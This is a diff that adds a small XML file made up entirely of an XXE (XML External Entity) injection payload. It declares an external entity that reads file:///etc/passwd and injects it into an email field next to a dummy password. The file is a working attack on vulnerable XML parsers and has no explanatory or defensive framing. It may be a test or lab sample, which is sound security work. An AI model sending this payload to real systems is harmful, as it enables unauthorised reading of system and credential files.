@@ -1,0 +1,10 @@
+<?xml version="1.0" encoding="UTF-8"?>
+  <!DOCTYPE foo [<!ENTITY test SYSTEM "file:///etc/passwd"> ]>
+  <deatils>
+    <email>
+    &test;
+  </email>
+  <password>
+    test 
+  </password>
+  </deatils>
